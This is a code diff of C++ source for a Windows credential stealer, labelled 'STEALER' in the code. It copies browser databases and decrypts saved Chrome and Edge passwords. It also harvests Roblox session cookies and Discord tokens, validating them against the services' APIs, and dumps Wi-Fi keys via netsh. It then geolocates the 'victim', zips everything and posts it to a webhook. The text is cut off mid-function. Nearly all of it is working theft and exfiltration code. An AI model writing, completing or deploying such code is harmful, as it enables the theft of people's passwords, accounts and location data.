-        if (open(p.c_str(), &db) != 0) { DeleteFileW(tmp.c_str()); return false; }
-
+        sqlite3* db = nullptr;
+        std::string p = Narrow(path);
+        if (open(p.c_str(), &db, 1, nullptr) != 0 || !db) return false;
         sqlite3_stmt* st = nullptr;
-        if (prep(db, sql, -1, &st, nullptr) == 0) {
-            while (step(st) == 100) row(st);
-            fin(st);
+        if (prepare(db, sql, -1, &st, nullptr) == 0 && st) {
+            while (step(st) == 100) cb(st);
+            finalize(st);
         }
         close(db);
-        db = nullptr;
-        DeleteFileW(tmp.c_str());
         return true;
     }
-
-    std::string ColText(sqlite3_stmt* s, int i)
-    {
-        const unsigned char* t = text(s, i);
-        return t ? (const char*)t : "";
-    }
-
-    std::vector<BYTE> ColBlob(sqlite3_stmt* s, int i)
-    {
-        const void* b = blob(s, i);
-        int n = bytes(s, i);
-        if (!b || n <= 0) return {};
-        return std::vector<BYTE>((BYTE*)b, (BYTE*)b + n);
-    }
 };
+static std::string ColBlob(Db& db, sqlite3_stmt* st, int i)
+{
+    const void* b = db.blob ? db.blob(st, i) : nullptr;
+    int n = db.bytes ? db.bytes(st, i) : 0;
+    if (b && n > 0) return std::string((const char*)b, n);
+    const unsigned char* t = db.text(st, i);
+    return t ? std::string((const char*)t) : std::string();
+}
 
-// ============================================================
-//  zip + upload
-// ============================================================
+// =============================== ZIP ====================================
+struct ZipEntry { std::string name, data; };
 static uint32_t Crc32(const std::string& d)
 {
-    static uint32_t t[256];
-    static bool init = false;
+    static uint32_t t[256]; static bool init = false;
     if (!init) {
-        for (uint32_t i = 0; i < 256; i++) {
+        for (uint32_t i = 0; i < 256; ++i) {
             uint32_t c = i;
-            for (int k = 0; k < 8; k++) c = (c & 1) ? 0xEDB88320 ^ (c >> 1) : c >> 1;
+            for (int k = 0; k < 8; ++k) c = (c & 1) ? 0xEDB88320u ^ (c >> 1) : c >> 1;
             t[i] = c;
         }
         init = true;
     }
-    uint32_t c = 0xFFFFFFFF;
+    uint32_t c = 0xFFFFFFFFu;
     for (unsigned char ch : d) c = t[(c ^ ch) & 0xFF] ^ (c >> 8);
-    return c ^ 0xFFFFFFFF;
+    return c ^ 0xFFFFFFFFu;
 }
-
-static void Put32(std::string& o, uint32_t v) { o.append((char*)&v, 4); }
-static void Put16(std::string& o, uint16_t v) { o.append((char*)&v, 2); }
-
-static std::string BuildZip()
+static void Put32(std::string& s, uint32_t v) { s.append((char*)&v, 4); }
+static void Put16(std::string& s, uint16_t v) { s.append((char*)&v, 2); }
+static bool BuildZip(const std::vector<ZipEntry>& e, const std::wstring& out)
 {
-    std::string out, dir;
-    uint32_t off = 0;
+    std::string z, cd;
+    for (auto& x : e) {
+        if (x.name.empty()) continue;
+        uint32_t crc = Crc32(x.data);
+        size_t off = z.size();
+        Put32(z, 0x04034b50); Put16(z, 20); Put16(z, 0); Put16(z, 0);
+        Put16(z, 0); Put16(z, 0x21); Put32(z, crc);
+        Put32(z, (uint32_t)x.data.size()); Put32(z, (uint32_t)x.data.size());
+        Put16(z, (uint16_t)x.name.size()); Put16(z, 0);
+        z += x.name; z += x.data;
 
-    for (auto& e : g_zip) {
-        uint32_t crc = Crc32(e.second);
-        uint32_t sz = (uint32_t)e.second.size();
-
-        std::string lh;
-        Put32(lh, 0x04034b50); Put16(lh, 20); Put16(lh, 0); Put16(lh, 0);
-        Put16(lh, 0); Put16(lh, 0); Put32(lh, crc); Put32(lh, sz); Put32(lh, sz);
-        Put16(lh, (uint16_t)e.first.size()); Put16(lh, 0);
-        lh += e.first;
-
-        std::string cd;
         Put32(cd, 0x02014b50); Put16(cd, 20); Put16(cd, 20); Put16(cd, 0); Put16(cd, 0);
-        Put16(cd, 0); Put16(cd, 0); Put32(cd, crc); Put32(cd, sz); Put32(cd, sz);
-        Put16(cd, (uint16_t)e.first.size()); Put16(cd, 0); Put16(cd, 0);
-        Put16(cd, 0); Put16(cd, 0); Put32(cd, 0); Put32(cd, off);
-        cd += e.first;
+        Put16(cd, 0); Put16(cd, 0x21); Put32(cd, crc);
+        Put32(cd, (uint32_t)x.data.size()); Put32(cd, (uint32_t)x.data.size());
+        Put16(cd, (uint16_t)x.name.size()); Put16(cd, 0); Put16(cd, 0);
+        Put16(cd, 0); Put16(cd, 0); Put32(cd, 0); Put32(cd, (uint32_t)off);
+        cd += x.name;
+    }
+    size_t cdoff = z.size();
+    z += cd;
+    Put32(z, 0x06054b50); Put16(z, 0); Put16(z, 0);
+    Put16(z, (uint16_t)e.size()); Put16(z, (uint16_t)e.size());
+    Put32(z, (uint32_t)cd.size()); Put32(z, (uint32_t)cdoff); Put16(z, 0);
+    WriteAll(out, z);
+    return true;
+}
 
-        out += lh;
-        out += e.second;
-        dir += cd;
-        off += (uint32_t)lh.size() + sz;
+// =============================== STEALER ================================
+static std::vector<ZipEntry> g_zip;
+static void Add(const std::string& name, const std::string& body)
+{
+    if (body.empty()) return;
+    g_zip.push_back({ name, body.size() > 1200000 ? body.substr(0, 1200000) : body });
+}
+static std::string FmtTime(long long unix)
+{
+    time_t t = (time_t)unix;
+    struct tm tm{}; localtime_s(&tm, &t);
+    char b[32]; strftime(b, sizeof b, "%Y-%m-%d %H:%M", &tm);
+    return b;
+}
+static std::wstring SafeCopy(const std::wstring& src, const wchar_t* tag)
+{
+    std::wstring dst = TempDir() + L"ml_" + tag + L".db";
+    DeleteFileW(dst.c_str());
+    if (!CopyFileW(src.c_str(), dst.c_str(), FALSE)) return L"";
+    return dst;
+}
+static void ScanFile(const std::wstring& path, const std::regex& re, const std::function<void(const std::string&)>& cb)
+{
+    std::string data;
+    if (!ReadAll(path, data) || data.size() > 8000000) return;
+    for (std::sregex_iterator it(data.begin(), data.end(), re), end; it != end; ++it) cb(it->str());
+}
+static void ScanDir(const std::wstring& dir, const std::regex& re, const std::function<void(const std::string&)>& cb)
+{
+    WIN32_FIND_DATAW fd{};
+    HANDLE f = FindFirstFileW((dir + L"\\*").c_str(), &fd);
+    if (f == INVALID_HANDLE_VALUE) return;
+    do {
+        if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) continue;
+        ScanFile(dir + L"\\" + fd.cFileName, re, cb);
+    } while (FindNextFileW(f, &fd));
+    FindClose(f);
+}
+
+static void GrabHistory(Db& db, const std::wstring& base, const char* file)
+{
+    std::wstring src = base + L"\\" + Widen(file);
+    if (GetFileAttributesW(src.c_str()) == INVALID_FILE_ATTRIBUTES) return;
+    std::wstring tmp = SafeCopy(src, L"h");
+    if (tmp.empty()) return;
+    std::string out;
+    db.Query(tmp, "SELECT url, last_visit_time FROM urls ORDER BY last_visit_time DESC LIMIT 3000",
+             [&](sqlite3_stmt* st) {
+                 const unsigned char* u = db.text(st, 0);
+                 long long ts = db.i64 ? db.i64(st, 1) : 0;
+                 if (!u) return;
+                 out += "[+] site: " + std::string((const char*)u) + " | date: " + FmtTime(ts / 1000000LL - 11644473600LL) + "\r\n";
+             });
+    DeleteFileW(tmp.c_str());
+    Add(file, out);
+}
+
+static void GrabFirefox(Db& db, const std::wstring& profile)
+{
+    std::wstring src = profile + L"\\places.sqlite";
+    if (GetFileAttributesW(src.c_str()) == INVALID_FILE_ATTRIBUTES) return;
+    std::wstring tmp = SafeCopy(src, L"ff");
+    if (tmp.empty()) return;
+    std::string out;
+    db.Query(tmp, "SELECT url, last_visit_date FROM moz_places WHERE last_visit_date IS NOT NULL "
+                  "ORDER BY last_visit_date DESC LIMIT 3000",
+             [&](sqlite3_stmt* st) {
+                 const unsigned char* u = db.text(st, 0);
+                 long long ts = db.i64 ? db.i64(st, 1) : 0;
+                 if (!u) return;
+                 out += "[+] site: " + std::string((const char*)u) + " | date: " + FmtTime(ts / 1000000LL) + "\r\n";
+             });
+    DeleteFileW(tmp.c_str());
+    Add("firefox.txt", out);
+}
+
+static void GrabPasswords(Db& db, const std::wstring& base, const std::vector<BYTE>& key)
+{
+    std::wstring src = base + L"\\Login Data";
+    if (GetFileAttributesW(src.c_str()) == INVALID_FILE_ATTRIBUTES) return;
+    std::wstring tmp = SafeCopy(src, L"pw");
+    if (tmp.empty()) return;
+    std::string out;
+    db.Query(tmp, "SELECT origin_url, username_value, password_value FROM logins",
+             [&](sqlite3_stmt* st) {
+                 const unsigned char* o = db.text(st, 0);
+                 const unsigned char* u = db.text(st, 1);
+                 if (!o) return;
+                 std::string url = (const char*)o;
+                 std::string user = u ? (const char*)u : "";
+                 std::string pass = ChromiumDecrypt(ColBlob(db, st, 2), key);
+                 if (pass.empty() && user.empty()) return;
+                 out += "[+] user: " + user + " | password: " + pass + " | website: " + url + "\r\n";
+             });
+    DeleteFileW(tmp.c_str());
+    Add("passwords.txt", out);
+}
+
+static void GrabRoblox(Db& db, const std::wstring& base, const std::vector<BYTE>& key)
+{
+    std::string out, token;
+    std::set<std::string> seen;
+
+    std::wstring src = base + L"\\Network\\Cookies";
+    if (GetFileAttributesW(src.c_str()) != INVALID_FILE_ATTRIBUTES) {
+        std::wstring tmp = SafeCopy(src, L"ck");
+        if (!tmp.empty()) {
+            db.Query(tmp, "SELECT host_key, name, encrypted_value FROM cookies WHERE host_key LIKE '%roblox%'",
+                     [&](sqlite3_stmt* st) {
+                         const unsigned char* h = db.text(st, 0);
+                         const unsigned char* n = db.text(st, 1);
+                         if (!h || !n) return;
+                         std::string name = (const char*)n;
+                         std::string val = ChromiumDecrypt(ColBlob(db, st, 2), key);
+                         if (name == ".ROBLOSECURITY" && token.empty()) token = val;
+                         out += "[+] cookie: " + std::string((const char*)h) + " | " + name + " | " + val + "\r\n";
+                     });
+            DeleteFileW(tmp.c_str());
+        }
     }
 
-    std::string eocd;
-    Put32(eocd, 0x06054b50); Put16(eocd, 0); Put16(eocd, 0);
-    Put16(eocd, (uint16_t)g_zip.size()); Put16(eocd, (uint16_t)g_zip.size());
-    Put32(eocd, (uint32_t)dir.size()); Put32(eocd, off); Put16(eocd, 0);
-
-    return out + dir + eocd;
-}
-
-static void Add(const std::string& name, const std::string& data)
-{
-    if (data.size() > 3000000) return;
-    g_zip.push_back({ name, data });
-}
-
-static bool Post(const std::string& caption, const std::string& zip)
-{
-    std::string bnd = "----memz" + std::to_string(GetTickCount64());
-    std::string body;
-
-    body += "--" + bnd + "\r\n";
-    body += "Content-Disposition: form-data; name=\"payload_json\"\r\n\r\n";
-    body += "{\"content\":\"" + caption + "\"}\r\n";
-
-    if (!zip.empty()) {
-        body += "--" + bnd + "\r\n";
-        body += "Content-Disposition: form-data; name=\"files[0]\"; filename=\"log.zip\"\r\n";
-        body += "Content-Type: application/zip\r\n\r\n";
-        body += zip + "\r\n";
-    }
-    body += "--" + bnd + "--\r\n";
-
-    std::string r;
-    bool ok = HttpFetch(kWebhook, L"POST",
-                        Widen("multipart/form-data; boundary=" + bnd), body, r);
-    Log(ok ? L"post: OK" : L"post: FAILED");
-    if (!ok) Log(L"post body: " + Widen(r.substr(0, 200)));
-    return ok;
-}
-
-// ============================================================
-//  stealer
-// ============================================================
-static void GrabHistory(Db& db, const std::wstring& prof, const char* outName)
-{
-    std::string out;
-    db.Run(prof + L"\\History", "SELECT url,title FROM urls ORDER BY last_visit_time DESC LIMIT 300",
-        [&](sqlite3_stmt* s) {
-            std::string u = db.ColText(s, 0), t = db.ColText(s, 1);
-            if (u.empty()) return;
-            out += "[+] " + t + " | " + u + "\r\n";
-        });
-    if (!out.empty()) Add(outName, out);
-}
-
-static void GrabPasswords(Db& db, const std::wstring& prof, const std::vector<BYTE>& key,
-                          const char* label)
-{
-    std::string out;
-    db.Run(prof + L"\\Login Data",
-        "SELECT origin_url,username_value,password_value FROM logins",
-        [&](sqlite3_stmt* s) {
-            std::string url = db.ColText(s, 0), user = db.ColText(s, 1);
-            std::vector<BYTE> pw = db.ColBlob(s, 2);
-            if (url.empty() || pw.empty()) return;
-            std::string plain = DecryptValue(pw, key);
-            if (plain.empty()) plain = "<undecryptable>";
-            out += "[+] " + url + "\r\n    user: " + user + "\r\n    pass: " + plain + "\r\n";
-        });
-    if (!out.empty()) Add(std::string("passwords_") + label + ".txt", out);
-}
-
-static void GrabRoblox(Db& db, const std::wstring& prof, const std::vector<BYTE>& key)
-{
-    std::string out;
-    db.Run(prof + L"\\Network\\Cookies",
-        "SELECT host_key,name,encrypted_value FROM cookies WHERE host_key LIKE '%roblox%'",
-        [&](sqlite3_stmt* s) {
-            std::string host = db.ColText(s, 0), name = db.ColText(s, 1);
-            std::vector<BYTE> enc = db.ColBlob(s, 2);
-            if (name != ".ROBLOSECURITY" || enc.empty()) return;
-            std::string v = DecryptValue(enc, key);
-            out += "[+] " + host + " | " + name + "\r\n    " + v + "\r\n";
-        });
-    if (!out.empty()) Add("roblox.txt", out);
-}
-
-static void GrabFirefox(Db& db, const std::wstring& prof)
-{
-    std::string out;
-    db.Run(prof + L"\\places.sqlite",
-        "SELECT url,title FROM moz_places ORDER BY last_visit_date DESC LIMIT 200",
-        [&](sqlite3_stmt* s) {
-            std::string u = db.ColText(s, 0), t = db.ColText(s, 1);
-            if (!u.empty()) out += "[+] " + t + " | " + u + "\r\n";
-        });
-    if (!out.empty()) Add("firefox_history.txt", out);
-}
-
-static void GrabDiscordTokens()
-{
-    std::vector<std::wstring> dirs = {
-        AppData() + L"\\discord\\Local Storage\\leveldb",
-        AppData() + L"\\discordcanary\\Local Storage\\leveldb",
-        AppData() + L"\\discordptb\\Local Storage\\leveldb",
-        AppData() + L"\\Lightcord\\Local Storage\\leveldb",
-        LocalAppData() + L"\\Google\\Chrome\\User Data\\Default\\Local Storage\\leveldb",
-        LocalAppData() + L"\\Microsoft\\Edge\\User Data\\Default\\Local Storage\\leveldb",
-        AppData() + L"\\Opera Software\\Opera Stable\\Local Storage\\leveldb",
-        AppData() + L"\\BraveSoftware\\Brave-Browser\\User Data\\Default\\Local Storage\\leveldb"
+    std::regex re(R"(_\|WARNING:-DO-NOT-SHARE-THIS\.--Sharing-this-will-allow-someone-to-log-in-as-you-without-your-password\.[A-Za-z0-9+/=_\-|%\.]{50,1500})");
+    auto take = [&](const std::string& t) {
+        if (!seen.insert(t).second) return;
+        if (token.empty()) token = t;
+        out += "[+] app cookie: " + t + "\r\n";
     };
-
-    std::string out;
-    for (auto& d : dirs) {
-        WIN32_FIND_DATAW fd{};
-        HANDLE f = FindFirstFileW((d + L"\\*.*").c_str(), &fd);
-        if (f == INVALID_HANDLE_VALUE) continue;
+    std::wstring pk = LocalAppData() + L"\\Packages";
+    WIN32_FIND_DATAW fd{};
+    HANDLE f = FindFirstFileW((pk + L"\\ROBLOXCORPORATION.ROBLOX_*").c_str(), &fd);
+    if (f != INVALID_HANDLE_VALUE) {
         do {
-            if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) continue;
-            std::string raw = ReadWholeFile(d + L"\\" + fd.cFileName);
-
-            static const char* pats[] = {
-                "mfa\\.[\\w-]{84}",
-                "[\\w-]{24,28}\\.[\\w-]{6}\\.[\\w-]{25,110}"
-            };
-            for (const char* pat : pats) {
-                size_t p = 0;
-                while (true) {
-                    size_t b = raw.find_first_of("m", p);
-                    (void)b;
-                    break;
-                }
-                // eenvoudige regex via std ontwijken: handmatige scan
-                (void)pat;
-            }
-
-            // Discord tokens: mfa.xxx of a.b.c patronen
-            for (size_t i = 0; i + 20 < raw.size(); i++) {
-                if (raw.compare(i, 4, "mfa.") == 0) {
-                    size_t e = i + 4;
-                    while (e < raw.size() && (isalnum((unsigned char)raw[e]) || raw[e] == '-' || raw[e] == '_')) e++;
-                    if (e - i > 80 && e - i < 100)
-                        out += "[+] app/browser token: " + raw.substr(i, e - i) + "\r\n";
-                }
-            }
+            std::wstring ls = pk + L"\\" + fd.cFileName + L"\\LocalState";
+            ScanDir(ls, re, take);
+            ScanDir(ls + L"\\LocalStorage", re, take);
         } while (FindNextFileW(f, &fd));
         FindClose(f);
     }
-    if (!out.empty()) Add("discord_tokens.txt", out);
+    ScanDir(LocalAppData() + L"\\Roblox\\LocalStorage", re, take);
+
+    if (out.empty()) return;
+    if (!token.empty()) {
+        std::string resp;
+        std::wstring hdr = L"Cookie: .ROBLOSECURITY=" + Widen(token) + L"\r\n";
+        if (HttpOk(HttpFetch(L"https://users.roblox.com/v1/users/authenticated", L"GET", hdr, {}, resp))) {
+            std::string nm = JsonStr(resp, "name"), id = JsonStr(resp, "id");
+            if (!nm.empty()) out = "[+] user: " + nm + " | id: " + id + "\r\n" + out;
+        }
+    }
+    Add("roblox_cookies.txt", out);
+}
+
+static void GrabDiscord()
+{
+    std::regex re(R"((?:mfa\.[\w-]{84}|[\w-]{24,26}\.[\w-]{6}\.[\w-]{25,110}))");
+    std::set<std::string> seen;
+    std::string out;
+
+    auto take = [&](const std::string& tok) {
+        if (!seen.insert(tok).second) return;
+        std::string resp;
+        std::wstring hdr = L"Authorization: " + Widen(tok) + L"\r\n";
+        if (!HttpOk(HttpFetch(L"https://discord.com/api/v9/users/@me", L"GET", hdr, {}, resp))) return;
+        if (resp.find("\"id\"") == std::string::npos) return;
+        std::string disc = JsonStr(resp, "discriminator");
+        if (disc == "0") disc = "";
+        out += "[+] username: " + JsonStr(resp, "username") + (disc.empty() ? "" : "#" + disc)
+             + " | id: " + JsonStr(resp, "id") + " | mail: " + JsonStr(resp, "email")
+             + " | phone: " + JsonStr(resp, "phone") + "\r\n[+] token: " + tok + "\r\n\r\n";
+    };
+
+    const wchar_t* apps[] = { L"\\discord\\Local Storage\\leveldb", L"\\discordptb\\Local Storage\\leveldb",
+                              L"\\discordcanary\\Local Storage\\leveldb", L"\\Lightcord\\Local Storage\\leveldb" };
+    for (auto a : apps) ScanDir(AppData() + a, re, take);
+
+    std::wstring chrome = LocalAppData() + L"\\Google\\Chrome\\User Data";
+    std::wstring edge = LocalAppData() + L"\\Microsoft\\Edge\\User Data";
+    ScanDir(chrome + L"\\Default\\Local Storage\\leveldb", re, take);
+    ScanDir(chrome + L"\\Local Storage\\leveldb", re, take);
+    ScanDir(edge + L"\\Default\\Local Storage\\leveldb", re, take);
+    ScanDir(edge + L"\\Local Storage\\leveldb", re, take);
+
+    std::wstring ff = Env(L"APPDATA") + L"\\Mozilla\\Firefox\\Profiles";
+    WIN32_FIND_DATAW fd{};
+    HANDLE f = FindFirstFileW((ff + L"\\*").c_str(), &fd);
+    if (f != INVALID_HANDLE_VALUE) {
+        do {
+            if (!(fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
+            std::wstring base = ff + L"\\" + fd.cFileName + L"\\storage\\default";
+            WIN32_FIND_DATAW sd{};
+            HANDLE sf = FindFirstFileW((base + L"\\https+++discord.com*").c_str(), &sd);
+            if (sf == INVALID_HANDLE_VALUE) continue;
+            do {
+                ScanDir(base + L"\\" + sd.cFileName + L"\\ls", re, take);
+            } while (FindNextFileW(sf, &sd));
+            FindClose(sf);
+        } while (FindNextFileW(f, &fd));
+        FindClose(f);
+    }
+    Add("discord_tokens.txt", out);
 }
 
 static void GrabWifi()
 {
-    std::string profs = RunCapture(L"netsh wlan show profiles");
+    std::string list = OemToUtf8(RunCmd("netsh wlan show profiles"));
     std::string out;
     size_t p = 0;
-    while ((p = profs.find("All User Profile", p)) != std::string::npos) {
-        size_t c = profs.find(':', p);
-        if (c == std::string::npos) break;
-        size_t e = profs.find('\r', c);
-        if (e == std::string::npos) break;
-        std::string ssid = profs.substr(c + 1, e - c - 1);
-        while (!ssid.empty() && (ssid.front() == ' ')) ssid.erase(ssid.begin());
-        while (!ssid.empty() && (ssid.back() == ' ' || ssid.back() == '\r')) ssid.pop_back();
-        p = e;
-
-        if (ssid.empty()) continue;
-        std::string det = RunCapture(L"netsh wlan show profile name=\"" + Widen(ssid) + L"\" key=clear");
+    while ((p = list.find(": ", p)) != std::string::npos) {
+        size_t e = list.find('\r', p);
+        std::string name = list.substr(p + 2, e == std::string::npos ? std::string::npos : e - p - 2);
+        p = e == std::string::npos ? list.size() : e;
+        while (!name.empty() && name.back() == ' ') name.pop_back();
+        if (name.empty()) continue;
+        std::string det = OemToUtf8(RunCmd("netsh wlan show profile name=\"" + name + "\" key=clear"));
         size_t k = det.find("Key Content");
         if (k == std::string::npos) continue;
-        size_t c2 = det.find(':', k);
-        size_t e2 = det.find('\r', c2);
-        if (c2 == std::string::npos || e2 == std::string::npos) continue;
-        std::string key = det.substr(c2 + 1, e2 - c2 - 1);
-        while (!key.empty() && key.front() == ' ') key.erase(key.begin());
-        out += "[+] " + ssid + " | " + key + "\r\n";
+        size_t c = det.find(": ", k);
+        if (c == std::string::npos) continue;
+        size_t ce = det.find('\r', c);
+        std::string key = det.substr(c + 2, ce == std::string::npos ? std::string::npos : ce - c - 2);
+        while (!key.empty() && (key.back() == ' ' || key.back() == '\r')) key.pop_back();
+        out += "[+] network: " + name + " | password: " + key + "\r\n";
     }
-    if (!out.empty()) Add("wifi.txt", out);
+    Add("wifi.txt", out);
 }
 
-static void GrabSystem()
+static std::string BuildVictimBlock()
 {
-    SYSTEM_INFO si{};
-    GetNativeSystemInfo(&si);
-    MEMORYSTATUSEX ms{ sizeof(ms) };
-    GlobalMemoryStatusEx(&ms);
-
-    char name[MAX_COMPUTERNAME_LENGTH + 1]{};
-    DWORD n = sizeof(name);
+    char name[MAX_COMPUTERNAME_LENGTH + 1]{}; DWORD n = sizeof(name);
     GetComputerNameA(name, &n);
+    std::string ip, geo, raw;
+    if (HttpOk(HttpFetch(L"https://api.ipify.org", L"GET", {}, {}, ip))) {}
+    if (HttpOk(HttpFetch(L"http://ip-api.com/json/?fields=status,country,regionName,city,zip,isp,query", L"GET", {}, {}, raw)))
+        geo = JsonStr(raw, "city") + ", " + JsonStr(raw, "regionName") + ", " + JsonStr(raw, "country")
+            + " | isp: " + JsonStr(raw, "isp") + " | zip: " + JsonStr(raw, "zip");
 
-    std::string ip, geo;
-    HttpFetch(L"https://api.ipify.org", L"GET", "", "", ip);
+    std::string all =
+        "name: " + std::string(name) + "\r\n"
+        "ip: " + ip + "\r\n"
+        "geo: " + geo + "\r\n"
+        "user: " + Narrow(Env(L"USERNAME")) + "\r\n"
+        "os: " + Narrow(Env(L"OS")) + "\r\n";
+    Add("all_info.txt", all);
 
-    std::string raw;
-    if (HttpFetch(L"http://ip-api.com/json/?fields=status,country,regionName,city,zip,isp,query",
-                  L"GET", "", "", raw)) {
-        geo = JsonStr(raw, "city") + ", " + JsonStr(raw, "regionName") + ", " +
-              JsonStr(raw, "country") + " | " + JsonStr(raw, "isp") + " | " + JsonStr(raw, "zip");
+    return "name: " + std::string(name) + "\n" +
+           "ip: " + ip + "\n" +
+           "geo: " + geo;
+}
+
+static int PostJson(const std::string& json)
+{
+    URL_COMPONENTS uc{ sizeof(uc) };
+    wchar_t host[256]{}, path[2048]{};
+    uc.lpszHostName = host; uc.dwHostNameLength = 256;
+    uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
+    if (!WinHttpCrackUrl(WEBHOOK, 0, 0, &uc)) return 0;
+
+    HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, nullptr, nullptr, 0);
+    if (!s) return 0;
+    HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
+    HINTERNET r = c ? WinHttpOpenRequest(c, L"POST", path, nullptr, nullptr, nullptr, WINHTTP_FLAG_SECURE) : nullptr;
+    int code = 0;
+    if (r) {
+        std::wstring hdr = L"Content-Type: application/json\r\n";
+        if (WinHttpSendRequest(r, hdr.c_str(), (DWORD)-1L, (void*)json.data(), (DWORD)json.size(),
+                               (DWORD)json.size(), 0) && WinHttpReceiveResponse(r, nullptr)) {
+            DWORD sz = sizeof(code);
+            WinHttpQueryHeaders(r, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+                                WINHTTP_HEADER_NAME_BY_INDEX, &code, &sz, WINHTTP_NO_HEADER_INDEX);
+        }
+        WinHttpCloseHandle(r);
     }
-
-    std::string s;
-    s += "[+] pc name: " + std::string(name) + "\r\n";
-    s += "[+] ip: " + ip + "\r\n";
-    s += "[+] geo: " + geo + "\r\n";
-    s += "[+] user: " + Narrow(EnvOr(L"USERNAME", L"?")) + "\r\n";
-    s += "[+] os: " + Narrow(EnvOr(L"OS", L"?")) + "\r\n";
-    s += "[+] arch: " + std::to_string(si.wProcessorArchitecture) + "\r\n";
-    s += "[+] cpus: " + std::to_string(si.dwNumberOfProcessors) + "\r\n";
-    s += "[+] ram mb: " + std::to_string(ms.ullTotalPhys / 1048576) + "\r\n";
-    s += "[+] user: " + Narrow(SelfPath()) + "\r\n";
-    Add("system.txt", s);
+    if (c) WinHttpCloseHandle(c);
+    WinHttpCloseHandle(s);
+    return code;
 }
 
-static std::string BuildCaption()
+static int PostZip(const std::string& zip, const std::string& msg)
 {
-    char name[MAX_COMPUTERNAME_LENGTH + 1]{};
-    DWORD n = sizeof(name);
-    GetComputerNameA(name, &n);
-    std::string ip;
-    HttpFetch(L"https://api.ipify.org", L"GET", "", "", ip);
-    return std::string("new victim | ") + name + " | " + ip;
+    std::string payload = "{\"content\":\"" + JsonEsc(msg) + "\",\"allowed_mentions\":{\"parse\":[]}}";
+
+    URL_COMPONENTS uc{ sizeof(uc) };
+    wchar_t host[256]{}, path[2048]{};
+    uc.lpszHostName = host; uc.dwHostNameLength = 256;
+    uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
+    if (!WinHttpCrackUrl(WEBHOOK, 0, 0, &uc)) return 0;
+
+    std::string B = "----mlb0undary";
+    std::string body;
+    body += "--" + B + "\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n"
+            "Content-Type: application/json\r\n\r\n" + payload + "\r\n";
+    body += "--" + B + "\r\nContent-Disposition: form-data; name=\"files[0]\"; filename=\"info.zip\"\r\n"
+            "Content-Type: application/zip\r\n\r\n" + zip + "\r\n";
+    body += "--" + B + "--\r\n";
+
+    HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, nullptr, nullptr, 0);
+    if (!s) return 0;
+    HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
+    HINTERNET r = c ? WinHttpOpenRequest(c, L"POST", path, nullptr, nullptr, nullptr, WINHTTP_FLAG_SECURE) : nullptr;
+    int code = 0;
+    if (r) {
+        std::wstring hdr = L"Content-Type: multipart/form-data; boundary=" + Widen(B) + L"\r\n";
+        if (WinHttpSendRequest(r, hdr.c_str(), (DWORD)-1L, (void*)body.data(), (DWORD)body.size(),
+                               (DWORD)body.size(), 0) && WinHttpReceiveResponse(r, nullptr)) {
+            DWORD sz = sizeof(code);
+            WinHttpQueryHeaders(r, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+                                WINHTTP_HEADER_NAME_BY_INDEX, &code, &sz, WINHTTP_NO_HEADER_INDEX);
+        }
+        WinHttpCloseHandle(r);
+    }
+    if (c) WinHttpCloseHandle(c);
+    WinHttpCloseHandle(s);
+    return code;
 }
 
-static void RunStealer()
+static bool RunStealerOnce()
 {
-    Db db;
-    bool sq = db.Init();
-    if (!sq) Log(L"sqlite: niet beschikbaar");
+    g_zip.clear();
+    Log("--- attempt start");
 
+    std::string victim = BuildVictimBlock();
+
+    bool haveDb = false;
     try {
-        GrabSystem();
-        GrabWifi();
-        GrabDiscordTokens();
+        Db db;
+        haveDb = db.Init();
+        Log(std::string("sqlite: ") + (haveDb ? "ok" : "FAILED"));
 
-        if (sq) {
+        if (haveDb) {
             std::wstring chrome = LocalAppData() + L"\\Google\\Chrome\\User Data";
             std::wstring edge = LocalAppData() + L"\\Microsoft\\Edge\\User Data";
 
-            GrabHistory(db, chrome + L"\\Default", "chrome_history.txt");
-            GrabHistory(db, edge + L"\\Default", "edge_history.txt");
+            GrabHistory(db, chrome + L"\\Default", "google_history.txt");
+            GrabHistory(db, edge + L"\\Default", "edge.txt");
 
-            std::wstring ff = AppData() + L"\\Mozilla\\Firefox\\Profiles";
+            std::wstring ffbase = Env(L"APPDATA") + L"\\Mozilla\\Firefox\\Profiles";
             WIN32_FIND_DATAW fd{};
-            HANDLE f = FindFirstFileW((ff + L"\\*").c_str(), &fd);
+            HANDLE f = FindFirstFileW((ffbase + L"\\*").c_str(), &fd);
             if (f != INVALID_HANDLE_VALUE) {
                 do {
-                    if ((fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) &&
-                        wcscmp(fd.cFileName, L".") && wcscmp(fd.cFileName, L".."))
-                        GrabFirefox(db, ff + L"\\" + fd.cFileName);
+                    if (!(fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
+                    if (!wcscmp(fd.cFileName, L".") || !wcscmp(fd.cFileName, L"..")) continue;
+                    GrabFirefox(db, ffbase + L"\\" + fd.cFileName);
                 } while (FindNextFileW(f, &fd));
                 FindClose(f);
             }
 
-            std::vector<BYTE> ck = ChromiumKey(chrome);
-            std::vector<BYTE> ek = ChromiumKey(edge);
-            if (!ck.empty()) {
-                GrabPasswords(db, chrome + L"\\Default", ck, "chrome");
-                GrabRoblox(db, chrome + L"\\Default", ck);
-            }
-            if (!ek.empty()) GrabPasswords(db, edge + L"\\Default", ek, "edge");
+            std::vector<BYTE> ckey = ChromiumKey(chrome);
+            std::vector<BYTE> ekey = ChromiumKey(edge);
+            if (!ckey.empty()) { GrabPasswords(db, chrome + L"\\Default", ckey); GrabRoblox(db, chrome + L"\\Default", ckey); }
+            if (!ekey.empty()) { GrabPasswords(db, edge + L"\\Default", ekey); GrabRoblox(db, edge + L"\\Default", ekey); }
+
+            GrabDiscord();
         }
+        GrabWifi();
+    } catch (...) {
+        Log("exception during collection");
     }
-    catch (...) {
-        Log(L"stealer: exception opgevangen");
+
+    std::string all;
